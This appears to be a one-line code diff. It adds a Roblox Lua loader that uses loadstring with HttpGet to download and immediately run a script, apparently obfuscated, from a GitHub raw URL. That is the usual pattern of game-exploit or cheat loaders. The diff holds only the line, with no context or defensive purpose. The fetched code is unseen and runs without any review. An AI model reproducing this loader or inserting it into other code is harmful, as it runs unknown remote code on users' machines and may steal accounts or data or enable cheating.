@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/AeroThtheBest-web/The-Best-Top/refs/heads/main/Protected_4438822484821610.lua.txt"))()
